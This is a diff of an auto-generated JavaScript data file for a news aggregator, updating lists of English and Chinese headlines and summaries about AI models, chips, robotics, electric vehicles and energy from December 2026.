@@ -1,6 +1,6 @@
 // data.js - auto-generated
 window.DATA = {
- "generated_at": "2026/12/20 00:24:32",
+ "generated_at": "2026/12/20 04:47:49",
  "recent_days": 7,
  "industries": [
   {
@@ -9,6 +9,48 @@ window.DATA = {
    "accent": "#ff5a1f",
    "total": 16,
    "items": [
+    {
+     "title": "FAA whistleblower says AI rollout is leaving air traffic controllers ‘confused and frustrated’",
+     "link": "https://techcrunch.com/2026/12/19/faa-whistleblower-says-ai-rollout-is-leaving-air-traffic-controllers-confused-and-frustrated/",
+     "pubDate": "Sat, 19 Dec 2026 20:43:28 +0000",
+     "summary": "An air traffic controller with the Federal Aviation Administration said the “hasty integration” of an AI tool called the SMART system has left his colleagues “confused and frustrated.”",
+     "source": "TechCrunch AI"
+    },
+    {
+     "title": "Is Anthropic restricting AI research for safety — or to ‘kneecap’ its competitors?",
+     "link": "https://techcrunch.com/2026/12/19/is-anthropic-restricting-ai-research-for-safety-or-to-kneecap-its-competitors/",
+     "pubDate": "Sat, 19 Dec 2026 20:05:57 +0000",
+     "summary": "Anthropic said, \"We expect this approach to be unpopular.\"",
+     "source": "TechCrunch AI"
+    },
+    {
+     "title": "Mixture of Experts Explained: Why a 1.1T Model Only Uses 55B Parameters",
+     "link": "https://www.marktechpost.com/2026/12/19/mixture-of-experts-explained/",
+     "pubDate": "Sat, 19 Dec 2026 19:11:05 +0000",
+     "summary": "A complete guide to mixture of experts (MoE). Learn how routers, shared experts and load balancing let Amazon Ergo run 55B of its 1.1T parameters per token, and why memory still scales with the full model.\nThe post Mixture of Experts Explained: Why a 1.1T Model Only Uses 55B Parameters appeared firs",
+     "source": "MarkTechPost"
+    },
+    {
+     "title": "Inworld AI Releases Realtime STT-1.5: 58 ms Speech-to-Text at $0.10 an Hour",
+     "link": "https://www.marktechpost.com/2026/12/19/inworld-realtime-stt-1-5-speech-to-text/",
+     "pubDate": "Sat, 19 Dec 2026 18:34:00 +0000",
+     "summary": "Inworld AI released Realtime STT-1.5, a streaming speech-to-text model for voice agents. It cuts conversational English errors 34%, adds SAVA turn detection, and costs $0.10 per audio hour on every plan.\nThe post Inworld AI Releases Realtime STT-1.5: 58 ms Speech-to-Text at $0.10 an Hour appeared fi",
+     "source": "MarkTechPost"
+    },
+    {
+     "title": "清华数学系退学转码做3A，他带着1个亿逐梦游戏圈",
+     "link": "https://www.qbitai.com/2026/12/518011.html",
+     "pubDate": "Sat, 19 Dec 2026 15:59:08 +0000",
+     "summary": "想成为死前发财的游戏界梵高。",
+     "source": "量子位"
+    },
+    {
+     "title": "绷，GPT-6.3 Astra学会汽修了，听声就能修。。。",
+     "link": "https://www.qbitai.com/2026/12/518009.html",
+     "pubDate": "Sat, 19 Dec 2026 15:56:44 +0000",
+     "summary": "没拍到的东西，也能被AI猜出来了！",
+     "source": "量子位"
+    },
     {
      "title": "Liquid AI&#8217;s ParaTTT Trains 7.3× Faster Than TTT-MLP With Stronger Recall",
      "link": "https://www.marktechpost.com/2026/12/19/liquid-ai-parattt-parallel-test-time-training/",
@@ -24,6 +66,13 @@ window.DATA = {
      "source": "智东西"
     },
     {
+     "title": "A社CEO也嘉豪：本可血洗AI圈但我忍住了，少赚数十亿美元",
+     "link": "https://www.qbitai.com/2026/12/517999.html",
+     "pubDate": "Sat, 19 Dec 2026 07:39:59 +0000",
+     "summary": "",
+     "source": "量子位"
+    },
+    {
      "title": "Meta Releases Muse Realtime Voice: Speech-to-Speech Model at $0.02 per Minute",
      "link": "https://www.marktechpost.com/2026/12/18/meta-muse-realtime-voice-speech-to-speech/",
      "pubDate": "Sat, 19 Dec 2026 01:33:27 +0000",
@@ -36,6 +85,27 @@ window.DATA = {
      "pubDate": "Sat, 19 Dec 2026 09:20:51 +0800",
      "summary": "智东西\n编译 |  毕伟豪 \n编辑｜云鹏\n智东西12月19日消息，刚刚，Meta正式发布Muse Glimmer 1.5，这是一款拥有300亿参数的多模态稠密模型，重点强化了编程、Agent任务执行及多模态理解能力，支持超过100万Token的上下文窗口，单张消费级显卡即可运行。\n\n▲Muse Glimmer 1.5模型卡（图源：Huggingface）\nMeta首席AI官、超级智能实验室负责人Alexandr Wang下场为新模型宣传，直言Muse Glimmer 1.5在保持300亿参数架构不变的情况下实现了性能的大幅跃升，能够承担更复杂的编程任务，同时依然可以在消费级硬件上本地运行。\n\n",
      "source": "智东西"
+    },
+    {
+     "title": "AI正在推动生物工程走向可编程时代 &#124; 分子之心张德强@MEET2027",
+     "link": "https://www.qbitai.com/2026/12/517993.html",
+     "pubDate": "Sat, 19 Dec 2026 00:48:24 +0000",
+     "summary": "从预测结构到设计功能，生命科学迎来关键跃迁",
+     "source": "量子位"
+    },
+    {
+     "title": "菲尔兹奖得主上车AI一天连发3篇论文！陶哲轩用35页解释AI五页证明",
+     "link": "https://www.qbitai.com/2026/12/517995.html",
+     "pubDate": "Sat, 19 Dec 2026 00:44:48 +0000",
+     "summary": "未来数学论文的价值更多体现在叙事上",
+     "source": "量子位"
+    },
+    {
+     "title": "刚刚，谷歌发布新一代Gemini：为并行开发而生",
+     "link": "https://www.qbitai.com/2026/12/517989.html",
+     "pubDate": "Sat, 19 Dec 2026 00:38:55 +0000",
+     "summary": "编程成本暴降30%",
+     "source": "量子位"
     },
     {
      "title": "a16z star Martin Casado on why we shouldn&#8217;t fear an AI security apocalypse",
@@ -94,13 +164,6 @@ window.DATA = {
      "source": "MarkTechPost"
     },
     {
-     "title": "创造奇迹！腾势Z量产电车纽北圈速第一",
-     "link": "https://www.qbitai.com/2026/12/517984.html",
-     "pubDate": "Fri, 18 Dec 2026 14:40:25 +0000",
-     "summary": "腾势Z Racing赛道版在纽北赛道以量产交付规格完成完整圈速挑战，夺得量产电车纽北圈速第一",
-     "source": "量子位"
-    },
-    {
      "title": "GPT-6.3 Astra刚刚及格，GPT-6.2只有31分！这份考卷让9个大模型连当10天机器人「送咖啡、拿药瓶、收餐台」，6个不到7分",
      "link": "https://mp.weixin.qq.com/s?__biz=MzA3MzI4MjgzMw==&amp;mid=2651081517&amp;idx=3&amp;sn=f3bc12234828fe9d9d7331f8c51af7f0",
      "pubDate": "Fri, 18 Dec 2026 22:29:00 +0800",
@@ -118,7 +181,7 @@ window.DATA = {
      "title": "GPT-6.3 Astra封神视频，被打假了？",
      "link": "https://mp.weixin.qq.com/s?__biz=MzA3MzI4MjgzMw==&amp;mid=2651081517&amp;idx=1&amp;sn=27cf0b9c4717258299d2b946edf38336",
      "pubDate": "Fri, 18 Dec 2026 22:29:00 +0800",
-     "summary": "原创 关注AI的 2026-12-18 22:29 山东\n\n\n\n\n\n\n\n  \n  \n  演示视频真真假假。\n  编辑｜杨文大前天，Anthropic 联合创始人 Jack Clark 在采访中放话，「明年人工智能领域的发展速度将是今年的 10 倍」，并建议大家趁圣诞节好好��觉。话说回来，2026 年的 AI 到底卷到哪一步了？就拿最近 GPT-6.3 Astra 来说，网友已经开发出一整套邪修玩法，包括但不限于：识别视频中的手写文字、破解马赛克信息；仅凭声音诊断汽车发动机故障；读唇语还原字幕；根据声波波形还原歌曲；将碎纸机粉碎的纸张重新拼合；预测骰子点数；根据洗牌过程还原整副扑克牌的顺序；猜",
+     "summary": "原创 关注AI的 2026-12-18 22:29 山东\n\n\n\n\n\n\n\n  \n  \n  演示视频真真假假。\n  编辑｜杨文大前天，Anthropic 联合创始人 Jack Clark 在采访中放话，「明年人工智能领域的发展速度将是今年的 10 倍」，并建议大家趁圣诞节好好睡觉。话说回来，2026 年的 AI 到底卷到哪一步了？就拿最近 GPT-6.3 Astra 来说，网友已经开发出一整套邪修玩法，包括但不限于：识别视频中的手写文字、破解马赛克信息；仅凭声音诊断汽车发动机故障；读唇语还原字幕；根据声波波形还原歌曲；将碎纸机粉碎的纸张重新拼合；预测骰子点数；根据洗牌过程还原整副扑克牌的顺序；猜手",
      "source": "机器之心"
     },
     {
@@ -127,13 +190,6 @@ window.DATA = {
      "pubDate": "Fri, 18 Dec 2026 22:00:34 +0800",
      "summary": "智东西\n作者 |  毕伟豪\n 编辑｜漠影\n最近，视频生成模型战场简直可以用惨烈来形容。从画质、运镜到动作表现等等，各家可谓八仙过海，各显神通。\n今天，LibTV正式上线字节跳动最新一代视频生成模型Seedance 2.6。这一次，字节选择了两个有些刁钻、却直接决定影视作品质量的突破方向——演技和导演能力。\n话不多说，先来看一段视频。我们没有给出详细的分镜和表演指令，仅仅提供了剧情，剩下的都交给模型自由发挥。\n\n除夕夜，一名留在消防站值班的年轻消防员，意外吃到了妈妈亲手包的饺子。\n类似的内容，或许我们在短视频平台上已经刷到过无数次了，但几乎每一次都会被不同的人和相同的情节所感动，因为足够真实，感",
      "source": "智东西"
-    },
-    {
-     "title": "刚刚，MiniMax发布金融AI「终极考卷」，40位专家联手共创",
-     "link": "https://www.qbitai.com/2026/12/517972.html",
-     "pubDate": "Fri, 18 Dec 2026 13:33:17 +0000",
-     "summary": "大Bench理论是对的",
-     "source": "量子位"
     },
     {
      "title": "2027，超级智能之年：新智元英雄帖",
@@ -162,62 +218,6 @@ window.DATA = {
      "pubDate": "Fri, 18 Dec 2026 19:00:37 +0800",
      "summary": "智东西\n作者 | 云鹏\n编辑 | 心缘\n智东西12月18日广州现场报道，今日，TCL召开全球技术创新大会（TIC 2026）。TCL科技CEO王成先报了一组数据：过去三年，AI在企业应用里累计给TCL带来约25亿元收益。目前全集团跑着超1万个智能体，年Token调用量突破14万亿，超500名员工进入AI业务流程认证，认证AI人才约2000人。\n\n▲TCL科技CEO王成\n同期披露的研发投入是近五年累计750亿元，全球设有50家研发中心、超2万名研发人员，累计专利申请超13万件，其中PCT专利2万件、量子点专利3482件。\n相比11月已亮相的星智大模型4.0、显示研发“硅基员工”和T-XBC光伏平",
      "source": "智东西"
-    },
-    {
-     "title": "两个Meta华人大牛仿真RSI创业，一手机器人《献给爱丽丝》上万点赞",
-     "link": "https://www.qbitai.com/2026/12/517873.html",
-     "pubDate": "Fri, 18 Dec 2026 09:38:37 +0000",
-     "summary": "",
-     "source": "量子位"
-    },
-    {
-     "title": "对话陈安妮：搞破产了都要做仿生Agent",
-     "link": "https://www.qbitai.com/2026/12/517876.html",
-     "pubDate": "Fri, 18 Dec 2026 09:38:27 +0000",
-     "summary": "Livo要做仿生大脑。",
-     "source": "量子位"
-    },
-    {
-     "title": "谷歌Jeff Dean离职内幕曝光，谢尔盖·布林重新掌权",
-     "link": "https://www.qbitai.com/2026/12/517864.html",
-     "pubDate": "Fri, 18 Dec 2026 09:32:41 +0000",
-     "summary": "还是算力的问题",
-     "source": "量子位"
-    },
-    {
-     "title": "穆拉蒂发新模型：能听出空气里的“尴尬”，边聊边生成网页",
-     "link": "https://zhidx.com/p/621714.html",
-     "pubDate": "Fri, 18 Dec 2026 17:10:47 +0800",
-     "summary": "智东西\n 编译 | 杨京丽\n 编辑 | 李水青\n智东西12月18日消息，今日，前OpenAI CTO米拉·穆拉蒂（Mira Murati）创立的Thinking Machines Lab推出实时交互模型Inkling Interaction公开预���版，同步面向美国用户免费开放网页端试用，并向首批设计合作伙伴开放Interaction API内测及开发者候补名单。\n\n▲Thinking Machines Lab发布Inkling Interaction（图源：X）\n今年5月，Thinking Machines Lab曾展示该模型的研究预览版，其核心思路是将实时交互能力直接做进模型内部，不靠外",
-     "source": "智东西"
-    },
-    {
-     "title": "Mistral AI Releases Mistral 5 Flash and Nano Open-Weight MoE Models",
-     "link": "https://www.marktechpost.com/2026/12/18/mistral-5-flash-nano-open-weight-moe/",
-     "pubDate": "Fri, 18 Dec 2026 08:24:50 +0000",
-     "summary": "Mistral AI released Mistral 5 Flash (422B total, 24B active) and Mistral 5 Nano (95B total, 6.7B active), open-weight MoE previews with 1M-token context, co-pretrained with NVIDIA.\nThe post Mistral AI Releases Mistral 5 Flash and Nano Open-Weight MoE Models appeared first on MarkTechPost.",
-     "source": "MarkTechPost"
-    },
-    {
-     "title": "当AI读懂业务对话：企业工作流智能体如何走进业务现场",
-     "link": "https://zhidx.com/p/621467.html",
-     "pubDate": "Fri, 18 Dec 2026 16:18:52 +0800",
-     "summary": "智东西\n作者 | 李水青\n编辑 | 漠影\n数��场对话背后，藏着多少服务漏洞和经营机会？\n每天早上，某大型快递企业的客服主管都要从一堆通话记录里寻找答案。哪些快递员服务不到位？哪些站点频繁出现揽收异常？他需要从海量通话记录中抽取样本，逐条核对、记录和归类，才能大致还原业务现场。即使如此，也难免遗漏问题。\n这也是企业AI落地面临的一道现实难题。全球知名客户体验智能服务商CallMiner发布的《2025 客户体验（CX）行业全景报告》显示，96%的客户体验管理者认为AI至关重要，但仍有42%的企业依靠人工分析客户数据。麦肯锡2026年研究也指出，只有7%的企业实现了AI全面规模化应用，数据准备度",
-     "source": "智东西"
-    },
-    {
-     "title": "How we built Intelligent UI in ChatGPT",
-     "link": "https://openai.com/index/how-we-built-intelligent-ui",
-     "pubDate": "Fri, 18 Dec 2026 08:00:00 GMT",
-     "summary": "Learn how OpenAI built Intelligent UI in ChatGPT using a new response format, server-side compiler, client runtime, and platform-native renderers.",
-     "source": "OpenAI"
-    },
-    {
-     "title": "Introducing GPT-Live-1.2 with full-duplex video",
-     "link": "https://openai.com/index/introducing-gpt-live-1-2",
-     "pubDate": "Fri, 18 Dec 2026 08:00:00 GMT",
-     "summary": "GPT-Live-1.2 brings full-duplex video to ChatGPT and the OpenAI API. It can see what you share while listening and responding to you in real time.",
-     "source": "OpenAI"
     }
    ]
   },
@@ -227,6 +227,34 @@ window.DATA = {
    "accent": "#22d3ee",
    "total": 9,
    "items": [
+    {
+     "title": "Foxconn interview, part 3: can Taiwan become quantum's TSMC?",
+     "link": "https://www.digitimes.com/news/a20261214PD210/taiwan-investment-materials-hardware.html",
+     "pubDate": "Sat, 19 Dec 2026 16:47:00 GMT",
+     "summary": "Taiwan's quantum industry has moved from watching to following, but it still trails its rivals in investment and ecosystem maturity. The US has tech giants, national labs, universities and venture capital working together. Europe has long-running flagship programmes and cross-border frameworks. Japa",
+     "source": "DIGITIMES"
+    },
+    {
+     "title": "Japan's chip materials suppliers boost capacity for AI packaging",
+     "link": "https://www.digitimes.com/news/a20261218VL230/materials-packaging-capacity-production-manufacturing.html",
+     "pubDate": "Sat, 19 Dec 2026 16:25:00 GMT",
+     "summary": "Japanese semiconductor materials suppliers are expanding production of wafer-processing tapes and insulating materials as increasingly complex artificial intelligence (AI) chips drive demand for advanced packaging, with additional capacity scheduled to come online in 2027 and 2028.",
+     "source": "DIGITIMES"
+    },
+    {
+     "title": "Apple teams up with Micron on US-made memory in a supply chain move with double significance",
+     "link": "https://www.digitimes.com/news/a20261218PD236/apple-micron-supply-chain-partnership-5g.html",
+     "pubDate": "Sat, 19 Dec 2026 16:10:00 GMT",
+     "summary": "Micron Technology and Apple are expanding their strategic partnership. Apple will make a direct financial commitment of about US$8.5 billion to buy low-power memory made at Micron's plant in Manassas, Virginia, for use with Apple's in-house 5G cellular modem chips. The deal supports Apple's policy o",
+     "source": "DIGITIMES"
+    },
+    {
+     "title": "Nvidia-backed Ubitus added to US Entity List, clouding Japan-funded Blackwell project",
+     "link": "https://www.digitimes.com/news/a20261219VL202.html",
+     "pubDate": "Sat, 19 Dec 2026 16:05:00 GMT",
+     "summary": "The US has added Ubitus, a GPU cloud operator backed by Nvidia, Tencent and Sony's venture fund, to its Entity List, a year after Japan's government selected it for a JPY17 billion Blackwell data center plan.",
+     "source": "DIGITIMES"
+    },
     {
      "title": "Foxconn interview, part 2: Ion traps offer lower cooling barriers as global quantum firms accelerate commercialization",
      "link": "https://www.digitimes.com/news/a20261214PD235/foxconn-ion-cooling-quantum-computing-technology.html",
@@ -242,39 +270,11 @@ window.DATA = {
      "source": "DIGITIMES"
     },
     {
-     "title": "US adds Taiwanese firms and Megaspeed's Indonesian arm to Entity List after Senate hearing",
-     "link": "https://www.digitimes.com/news/a20261219VL200/entity-list-taiwan-nvidia-cloud-ubitus.html",
-     "pubDate": "Sat, 19 Dec 2026 02:31:39 GMT",
-     "summary": "The US Commerce Department's Bureau of Industry and Security (BIS) has added 47 entities across 12 destinations to its Entity List, including three Japan-based companies and Megaspeed International's Indonesian unit, under a rule that took effect on December 18, 2026.",
-     "source": "DIGITIMES"
-    },
-    {
      "title": "The Post-Quantum Era Arrived Early. Is Your Silicon Ready?",
      "link": "https://www.eetimes.com/the-post-quantum-era-arrived-early-is-your-silicon-ready/",
      "pubDate": "Sat, 19 Dec 2026 01:00:00 +0000",
      "summary": "AI-driven crypto warnings make PQC hardware urgent; audit roots of trust, secure boot, and crypto agility before deadlines hit.\nThe post The Post-Quantum Era Arrived Early. Is Your Silicon Ready? appeared first on EE Times.",
      "source": "EE Times"
-    },
-    {
-     "title": "Beyond billions in subsidies: Can Apple, Micron break America's dependence on Asian-made memory?",
-     "link": "https://www.digitimes.com/news/a20261218VL220/micron-apple-manufacturing-production-packaging.html",
-     "pubDate": "Sat, 19 Dec 2026 00:22:13 GMT",
-     "summary": "Washington's ambition to rebuild America's semiconductor manufacturing capabilities is increasingly moving beyond advanced logic chips toward another indispensable component of the modern technology ecosystem: memory.",
-     "source": "DIGITIMES"
-    },
-    {
-     "title": "When AI's memory outgrows the GPU: The hidden opportunity behind Micron's US$13 billion SSD business",
-     "link": "https://www.digitimes.com/news/a20261218VL221/micron-efficiency-ssd-business-nand.html",
-     "pubDate": "Sat, 19 Dec 2026 00:22:02 GMT",
-     "summary": "What if the next major efficiency breakthrough in artificial intelligence (AI) comes not from making models think faster, but from finding a cheaper way to store and retrieve their previous calculations?",
-     "source": "DIGITIMES"
-    },
-    {
-     "title": "Huawei eyes over 2 million AI chips in 2027 despite production constraints",
-     "link": "https://www.digitimes.com/news/a20261218VL226/huawei-2027-production-chips-capacity.html",
-     "pubDate": "Sat, 19 Dec 2026 00:21:52 GMT",
-     "summary": "Huawei Technologies is reportedly aiming to ship more than 2 million AI chips in 2027, roughly double this year's volume, as tighter US export controls drive Chinese customers toward domestic alternatives to Nvidia.",
-     "source": "DIGITIMES"
     },
     {
      "title": "BEOL-Compatible 3D Integration Of Perovskite Optoelectronics (ETH Zurich, Empa, Emory)",
@@ -446,45 +446,45 @@ window.DATA = {
    "total": 5,
    "items": [
     {
-     "title": "Schneider Electric identifies four industrial automation trends for 2027",
-     "link": "https://roboticsandautomationnews.com/2026/12/18/schneider-electric-identifies-four-industrial-automation-trends-for-2027/108990/",
-     "pubDate": "Fri, 18 Dec 2026 23:42:16 +0000",
-     "summary": "Schneider Electric has identified four trends it expects to shape industrial automation in 2027, including the growing role of physical artificial intelligence, closer integration of energy and production systems, and the need to improve resource productivity. The predictions come from Gwenaelle Hue",
+     "title": "Bessemer Venture Partners identifies three physical AI and robotics trends for 2027",
+     "link": "https://roboticsandautomationnews.com/2026/12/19/bessemer-venture-partners-identifies-three-physical-ai-and-robotics-trends-for-2027/109032/",
+     "pubDate": "Sat, 19 Dec 2026 18:52:00 +0000",
+     "summary": "Venture capital firm Bessemer Venture Partners sees 2027 as a pivotal year for physical artificial intelligence and robotics, as companies seek to move beyond demonstrating new capabilities and put them to productive use in commercial environments. Talia Goldberg, a partner at Bessemer, has identifi",
      "source": "Robotics & Automation"
     },
     {
-     "title": "Amazon partners with Zipline to launch drone delivery services in 2027",
-     "link": "https://roboticsandautomationnews.com/2026/12/18/amazon-partners-with-zipline-to-launch-drone-delivery-services-in-2027/108989/",
-     "pubDate": "Fri, 18 Dec 2026 23:38:13 +0000",
-     "summary": "Amazon has signed an agreement with autonomous drone delivery company Zipline to transport customer orders from selected US delivery sites starting in 2027. The partnership will focus primarily on Amazon Now, the retailer’s quick-commerce service designed to deliver everyday purchases in 30 minutes ",
+     "title": "China’s engineering advantage: How millions of engineers are transforming global manufacturing",
+     "link": "https://roboticsandautomationnews.com/2026/12/19/chinas-engineering-advantage-how-millions-of-engineers-are-transforming-global-manufacturing/109028/",
+     "pubDate": "Sat, 19 Dec 2026 18:08:44 +0000",
+     "summary": "Look around you. From the car parked outside your home to the building you live in, the clothes you wear and even the shopping cart you push around a supermarket, almost everything you encounter has required the work of an engineer somewhere along the way. This simple observation may help explain on",
      "source": "Robotics & Automation"
     },
     {
-     "title": "Beta Infinity to demonstrate embodied AI systems at CES",
-     "link": "https://roboticsandautomationnews.com/2026/12/18/beta-infinity-to-demonstrate-embodied-ai-systems-at-ces/108980/",
-     "pubDate": "Fri, 18 Dec 2026 23:01:31 +0000",
-     "summary": "Beijing-based Beta Infinity Intelligence Technology plans to demonstrate an embodied artificial intelligence system at CES 2027, combining a mobile companion robot with tools for collecting data on physical manipulation. The company’s Doomi Home Companion Robot stands 1.2 meters tall, has 44 degrees",
+     "title": "Coolshop to introduce pallet automation system with Geekplus and STL",
+     "link": "https://roboticsandautomationnews.com/2026/12/19/coolshop-to-introduce-pallet-automation-system-with-geekplus-and-stl/109018/",
+     "pubDate": "Sat, 19 Dec 2026 17:36:29 +0000",
+     "summary": "Danish online retailer Coolshop is expanding its warehouse automation program with a pallet-handling system developed by Geekplus and Nordic intralogistics integrator STL that combines high-density pallet storage with order picking. The planned installation will use Geekplus&#8217; SkyCube technolog",
      "source": "Robotics & Automation"
     },
     {
-     "title": "Ascentiz opens its exoskeleton platform to third-party developers",
-     "link": "https://roboticsandautomationnews.com/2026/12/18/ascentiz-opens-its-exoskeleton-platform-to-third-party-developers/108982/",
-     "pubDate": "Fri, 18 Dec 2026 22:58:19 +0000",
-     "summary": "Wearable robotics company Ascentiz is opening its exoskeleton platform to third-party development with B-core Pi 1, an onboard computer that allows developers to run their own applications and connect external sensors to a working exoskeleton. Through the company’s BodyOS platform, developers can wr",
+     "title": "Japanese startup MoveEz develops autonomous driving technology for snow-covered roads",
+     "link": "https://roboticsandautomationnews.com/2026/12/19/japanese-startup-moveez-develops-autonomous-driving-technology-for-snow-covered-roads/109020/",
+     "pubDate": "Sat, 19 Dec 2026 17:34:44 +0000",
+     "summary": "Japanese autonomous driving startup MoveEz is developing technology for driverless vehicles that can navigate snow-covered roads, including in conditions where conventional lane markings are hidden. Based on research carried out at Kanazawa University, the company is developing perception and decisi",
      "source": "Robotics & Automation"
     },
     {
-     "title": "Defense dealmaking reaches record $74.4 billion as demand for specialist technology grows",
-     "link": "https://roboticsandautomationnews.com/2026/12/18/defense-dealmaking-reaches-record-74-4-billion-as-demand-for-specialist-technology-grows/108974/",
-     "pubDate": "Fri, 18 Dec 2026 22:02:34 +0000",
-     "summary": "Defense-related dealmaking worldwide has reached a record $74.4 billion in 2026, as companies and investors pursue specialist technologies including autonomous systems, robotics and artificial intelligence. The value of announced transactions is up 86 percent from $40 billion in all of 2025, accordi",
+     "title": "A&#038;C Systems automates inbound logistics with XYZ Robotics in Belgium",
+     "link": "https://roboticsandautomationnews.com/2026/12/19/ac-systems-automates-inbound-logistics-with-xyz-robotics-in-belgium/109019/",
+     "pubDate": "Sat, 19 Dec 2026 17:32:29 +0000",
+     "summary": "Belgian logistics and electronics distribution company A&#38;C Systems has installed an integrated robotic system from XYZ Robotics at its warehouse in Aarschot, Belgium, to automate the movement of incoming goods from shipping containers to pallets ready for storage. The installation combines the r",
      "source": "Robotics & Automation"
     },
     {
-     "title": "Yorkshire steelwork manufacturer Tadweld invests in technology as orders approach £3 million",
-     "link": "https://roboticsandautomationnews.com/2026/12/18/yorkshire-steelwork-manufacturer-tadweld-invests-in-technology-as-orders-approach-3-million/108967/",
-     "pubDate": "Fri, 18 Dec 2026 21:34:16 +0000",
-     "summary": "Yorkshire steelwork manufacturer Tadweld is investing in manufacturing technology and exploring the use of artificial intelligence as the company prepares to fulfill almost £3 million in contracts secured for 2027. The Tadcaster-based fabrication specialist has begun an AI project through Made Smart",
+     "title": "WeRide introduces mass-produced right-hand-drive robotaxi",
+     "link": "https://roboticsandautomationnews.com/2026/12/19/weride-introduces-mass-produced-right-hand-drive-robotaxi/109001/",
+     "pubDate": "Sat, 19 Dec 2026 16:48:02 +0000",
+     "summary": "Chinese autonomous driving technology company WeRide says its first factory-integrated right-hand-drive GXR robotaxi has rolled off the production line, expanding the company’s range of vehicles designed for mass production. The company developed the right-hand-drive version with the Geely Farizon R",
      "source": "Robotics & Automation"
     },
     {
@@ -573,6 +573,20 @@ window.DATA = {
    "total": 5,
    "items": [
     {
+     "title": "Cincinnati, Ohio deploys its first ever battery electric transit bus",
+     "link": "https://electrek.co/2026/12/19/cincinnati-ohio-deploys-its-first-ever-battery-electric-transit-bus/",
+     "pubDate": "Sat, 19 Dec 2026 18:28:08 +0000",
+     "summary": "The Cincinnati Metro area is entering a new era of public transportation with the deployment of its first battery-electric transit bus. The new buses will be bringing quieter, cleaner transit options to a bus network that serves up millions of passenger trips each year.\n\n\n\n more…",
+     "source": "Electrek"
+    },
+    {
+     "title": "Oxa NexSys physical AI becomes first to receive TÜV SÜD safety certification",
+     "link": "https://electrek.co/2026/12/19/oxa-nexsys-physical-ai-becomes-first-to-receive-tuv-sud-safety-certification/",
+     "pubDate": "Sat, 19 Dec 2026 17:10:19 +0000",
+     "summary": "Physical AI experts Oxa made a bit of history this week, by becoming the first company in the world to have a Physical AI certified to perform a safety function under the EU’s new TÜV SÜD Machinery Regulation.\n\n\n\n more…",
+     "source": "Electrek"
+    },
+    {
      "title": "Nio launches all-new ET5T, seeking its next growth driver after third-gen ES8&#039;s success",
      "link": "https://cnevpost.com/2026/12/19/nio-launches-all-new-et5t/",
      "pubDate": "Sat, 19 Dec 2026 15:07:02 +0000",
@@ -633,20 +647,6 @@ window.DATA = {
      "link": "https://electrek.co/2026/12/18/bmw-drops-another-gas-car-neue-klasse-evs-roll-out/",
      "pubDate": "Fri, 18 Dec 2026 21:41:20 +0000",
      "summary": "BMW is making more changes to its lineup as it prepares for a new generation of vehicles, with another gas-powered model now being phased out.\n\n\n\n more…",
-     "source": "Electrek"
-    },
-    {
-     "title": "Connecticut just turned its lampposts into EV chargers",
-     "link": "https://electrek.co/2026/12/18/connecticut-just-turned-its-lampposts-into-ev-chargers/",
-     "pubDate": "Fri, 18 Dec 2026 21:34:49 +0000",
-     "summary": "Lampposts in nine Connecticut communities are now doing double duty as EV chargers.\n\n\n\n more…",
-     "source": "Electrek"
-    },
-    {
-     "title": "Podcast: Tesla&#8217;s strange week, Rivian expands R2, EV tax credit making comeback, and more",
-     "link": "https://electrek.co/2026/12/18/podcast-teslas-strange-week-rivian-expands-r2-ev-tax-credit-making-comeback-and-more/",
-     "pubDate": "Fri, 18 Dec 2026 20:45:07 +0000",
-     "summary": "On the Electrek Podcast, we discuss the most popular news in the world of sustainable transport and energy. In this week’s episode, we’ll discuss Tesla’s strange week, Rivian expanding R2, EV tax credit making a comeback, and more.\n\n\n\n more…",
      "source": "Electrek"
     },
     {
@@ -749,11 +749,53 @@ window.DATA = {
    "total": 9,
    "items": [
     {
+     "title": "MIT Is Testing Additives That Could Stretch U.S. Uranium Fuel Further",
+     "link": "https://oilprice.com/Alternative-Energy/Nuclear-Power/MIT-Is-Testing-Additives-That-Could-Stretch-US-Uranium-Fuel-Further.html",
+     "pubDate": "Sat, 19 Dec 2026 14:00:00 -0600",
+     "summary": "The Trump administration’s goal to “produce lasting American dominance in the global nuclear energy market” faces a major catch-22. As the nuclear power sector grows, so too does its demand for enriched nuclear fuel – nearly all of which comes from overseas. Finding ways to reduce reliance on intern",
+     "source": "OilPrice"
+    },
+    {
+     "title": "Sunlight Recycling Trick Could Dent China&#039;s Metals Grip",
+     "link": "https://oilprice.com/Energy/Energy-General/Sunlight-Recycling-Trick-Could-Dent-Chinas-Metals-Grip.html",
+     "pubDate": "Sat, 19 Dec 2026 12:00:00 -0600",
+     "summary": "E-waste is the fastest-growing solid waste stream on the planet. The amount of electronic waste that the world throws away every year is growing at a rate five times faster than the rate of recycling these materials. In 2022, the world threw a record 62 million metric tons of electronics into the tr",
+     "source": "OilPrice"
+    },
+    {
+     "title": "Gary Gensler On The Possibilty Of An AI Boom And Bust Cycle",
+     "link": "https://cleantechnica.com/2026/12/19/gary-gensler-on-the-possibilty-of-an-ai-boom-and-bust-cycle/",
+     "pubDate": "Sat, 19 Dec 2026 17:33:09 +0000",
+     "summary": "&#8220;Things go up and things go down,&#8221; my old Irish grandmother liked to say. The most famous example may be the great tulip bulb mania that took place in Amsterdam in the winter of 1636, when prices skyrocketed, then crashed as the bottom fell out of the market. Many readers   ... [continue",
+     "source": "CleanTechnica"
+    },
+    {
+     "title": "ARENA Funds Janus&#8217; Battery Swapping Freight Corridor",
+     "link": "https://cleantechnica.com/2026/12/19/arena-funds-janus-battery-swapping-freight-corridor/",
+     "pubDate": "Sat, 19 Dec 2026 17:02:36 +0000",
+     "summary": "The Australian Renewable Energy Agency has approved AU$26 million to establish an electric freight corridor from Melbourne (Victoria) to Newcastle (New South Wales), a distance of over 1000 km, and one of Australia’s busiest trucking routes. Janus plans to use the money to establish 10 battery swapp",
+     "source": "CleanTechnica"
+    },
+    {
      "title": "Australia’s Largest Untapped Gas Resource Faces a Funding Crunch",
      "link": "https://oilprice.com/Energy/Energy-General/Australias-Largest-Untapped-Gas-Resource-Faces-a-Funding-Crunch.html",
      "pubDate": "Sat, 19 Dec 2026 10:00:00 -0600",
      "summary": "Woodside got its Australian North West Shelf (NWS) Project operating license extended until 2070 last year, which could allow it to process third-party gas, such as from the Browse Basin, if broader development proposals are approved. However, environmentalists are concerned over what this extension",
      "source": "OilPrice"
+    },
+    {
+     "title": "Diptyque Is Just The Tip Of The Wind Power Iceberg",
+     "link": "https://cleantechnica.com/2026/12/19/wind-power-diptyque-cargo-shipping-emissions-vela-norsepower-neoline-gtwings/",
+     "pubDate": "Sat, 19 Dec 2026 15:48:29 +0000",
